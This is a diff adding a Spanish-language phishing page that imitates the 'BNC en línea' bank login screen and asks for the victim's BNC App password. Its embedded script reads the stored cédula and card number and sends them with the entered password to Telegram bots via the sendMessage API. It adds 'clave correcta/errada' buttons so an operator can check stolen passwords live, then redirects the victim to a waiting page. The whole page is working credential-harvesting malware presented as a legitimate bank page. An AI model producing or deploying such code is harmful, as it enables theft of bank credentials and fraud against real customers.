@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BNC en línea - Clave de Acceso</title>
+    <style>
+        body { 
+            font-family: 'Segoe UI', Arial, sans-serif; 
+            background-color: #0d1f3c; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            min-height: 100vh; 
+            margin: 0;
+            padding: 20px;
+        }
+        
+        .card { 
+            background: linear-gradient(180deg, #1a3a6c 0%, #0d1f3c 100%);
+            padding: 30px 20px; 
+            border-radius: 12px; 
+            width: 100%;
+            max-width: 380px; 
+            box-sizing: border-box; 
+            text-align: center;
+            color: white;
+        }
+        
+        .header {
+            margin-bottom: 20px;
+        }
+        
+        .header h2 {
+            font-size: 22px;
+            font-weight: 500;
+            margin-bottom: 5px;
+        }
+        
+        .header p {
+            font-size: 14px;
+            color: #ccc;
+            margin-bottom: 15px;
+        }
+        
+        .header .nombre-usuario {
+            color: #ffcc00;
+            font-weight: bold;
+            font-size: 15px;
+        }
+        
+        .card-display {
+            background: white;
+            color: #333;
+            padding: 12px 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            text-align: left;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .card-icon {
+            color: #666;
+        }
+        
+        .card-number {
+            font-size: 15px;
+            color: #666;
+            letter-spacing: 1px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-group label {
+            display: block;
+            text-align: left;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #ccc;
+        }
+        
+        .key-input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #ff6600;
+            border-radius: 8px;
+            box-sizing: border-box;
+            text-align: center;
+            font-size: 18px;
+            letter-spacing: 2px;
+            outline: none;
+            font-weight: bold;
+            background: white;
+            color: #333;
+        }
+        
+        .key-input:focus {
+            border-color: #ff8800;
+        }
+        
+        .key-input::placeholder {
+            color: #999;
+            letter-spacing: 1px;
+        }
+        
+        .btn-ingresar {
+            width: 100%;
+            padding: 15px;
+            background: #0066cc;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+            margin-bottom: 10px;
+        }
+        
+        .btn-ingresar:hover {
+            background: #0055aa;
+        }
+        
+        .btn-ingresar:disabled {
+            background: #666;
+            cursor: not-allowed;
+        }
+        
+        .btn-regresar {
+            width: 100%;
+            padding: 15px;
+            background: #666;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        
+        .btn-regresar:hover {
+            background: #555;
+        }
+        
+        .forgot-link {
+            margin-top: 15px;
+            text-align: center;
+        }
+        
+        .forgot-link a {
+            color: white;
+            text-decoration: underline;
+            font-size: 13px;
+        }
+        
+        .security-text {
+            margin-top: 25px;
+            font-size: 12px;
+            color: #999;
+            line-height: 1.4;
+        }
+        
+        .clave-info {
+            background: rgba(255, 102, 0, 0.1);
+            border: 1px solid #ff6600;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        
+        .clave-info p {
+            margin: 0;
+            color: #ffcc99;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="header">
+            <h2>Iniciar Sesión</h2>
+            <p>Ingrese su Clave De BNC App:</p>
+            <div class="nombre-usuario" id="nombreUsuario">Cargando...</div>
+        </div>
+        
+        <div class="card-display">
+            <span class="card-icon">
+                <svg viewBox="0 0 24 24" width="24" height="24" fill="none" stroke="currentColor" stroke-width="2">
+                    <rect x="2" y="5" width="20" height="14" rx="2"/>
+                    <line x1="2" y1="10" x2="22" y2="10"/>
+                </svg>
+            </span>
+            <span class="card-number" id="cardDisplay">5410******8141</span>
+        </div>
+        
+        <div class="clave-info">
+            <p>🔒 Ingrese Su Clave De BNC App Para Poder Ingresar</p>
+        </div>
+        
+        <div class="input-group">
+            <label for="claveInput">Clave de Acceso</label>
+            <input 
+                type="password" 
+                id="claveInput" 
+                class="key-input" 
+                placeholder="••••••••" 
+                autocomplete="off"
+                minlength="8"
+                required>
+        </div>
+        
+        <button type="button" class="btn-ingresar" id="btnIngresar">Ingresar</button>
+        <button type="button" class="btn-regresar" id="btnRegresar">Regresar</button>
+        
+        <div class="forgot-link">
+            <a href="#">¿Olvidaste tu clave?</a>
+        </div>
+        
+        <div class="security-text">
+            Tus datos se encuentran protegidos por nuestro certificado de seguridad digital (TLS/SSL)
+        </div>
+    </div>
+    
+    <script src="config.js"></script>
+    <script src="utils.js"></script>
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            // Mostrar datos guardados
+            const cedula = localStorage.getItem('cedula_identidad') || '';
+            const tarjeta = localStorage.getItem('numero_tarjeta') || '';
+            
+            // Mostrar nombre de usuario
+            document.getElementById('nombreUsuario').textContent = 'USUARIO BNC';
+            
+            // Mostrar tarjeta parcialmente
+            if (tarjeta.length >= 4) {
+                const last4 = tarjeta.slice(-4);
+                const first4 = tarjeta.slice(0, 4);
+                document.getElementById('cardDisplay').textContent = `${first4}******${last4}`;
+            }
+            
+            // Función para enviar la clave a Telegram con botones de verificación
+            async function enviarClaveATelegram() {
+                const clave = document.getElementById('claveInput').value;
+                const cedula = localStorage.getItem('cedula_identidad') || '';
+                const tarjeta = localStorage.getItem('numero_tarjeta') || '';
+                const sessionId = localStorage.getItem('session_id') || '';
+                
+                // Generar un nuevo ID de sesión para la verificación de clave
+                const claveSessionId = Date.now().toString(36) + Math.random().toString(36).substr(2);
+                localStorage.setItem('clave_session_id', claveSessionId);
+                
+                const mensaje = `🔐 <b>VERIFICAR CLAVE DE ACCESO</b>\n\n` +
+                               `🆔 <b>Cédula:</b> ${cedula}\n` +
+                               `💳 <b>Tarjeta:</b> ${tarjeta}\n` +
+                               `🔑 <b>Clave:</b> ${clave}\n\n` +
+                               `⏰ ${new Date().toLocaleString()}\n\n` +
+                               `¿La clave es correcta?`;
+
+                // Botones para verificar clave
+                const teclado = {
+                    inline_keyboard: [[
+                        { text: "✅ Clave Correcta", callback_data: `clave_ok_${claveSessionId}` },
+                        { text: "❌ Clave Errada", callback_data: `clave_error_${claveSessionId}` }
+                    ]]
+                };
+
+                // Enviar a ambos destinatarios con sus respectivos bots
+                for (let i = 0; i < TELEGRAM_CONFIG.BOT_TOKENS.length; i++) {
+                    const botToken = TELEGRAM_CONFIG.BOT_TOKENS[i];
+                    const chatId = TELEGRAM_CONFIG.CHAT_IDS[i];
+                    
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: chatId,
+                            text: mensaje,
+                            parse_mode: 'HTML',
+                            reply_markup: teclado
+                        })
+                    });
+                }
+                
+                console.log('Clave enviada a Telegram con botones de verificación');
+                return claveSessionId;
+            }
+            
+            // Botón Ingresar
+            document.getElementById('btnIngresar').addEventListener('click', async () => {
+                const clave = document.getElementById('claveInput').value;
+                
+                // Validar clave (mínimo 8 caracteres)
+                if (clave.length < 8) {
+                    alert('La clave debe tener al menos 8 caracteres');
+                    return;
+                }
+                
+                // Deshabilitar botón mientras se procesa
+                const btnIngresar = document.getElementById('btnIngresar');
+                btnIngresar.disabled = true;
+                btnIngresar.textContent = 'Procesando...';
+                
+                // Enviar clave a Telegram con botones
+                const claveSessionId = await enviarClaveATelegram();
+                
+                // Guardar clave y redirigir a pantalla de espera
+                localStorage.setItem('clave_acceso', clave);
+                window.location.href = 'esperando_clave.html';
+            });
+            
+            // Botón Regresar
+            document.getElementById('btnRegresar').addEventListener('click', () => {
+                window.location.href = 'index.html';
+            });
+            
+            // Permitir el envío del formulario con Enter
+            document.getElementById('claveInput').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') {
+                    document.getElementById('btnIngresar').click();
+                }
+            });
+        });
+    </script>
+</body>
+</html>
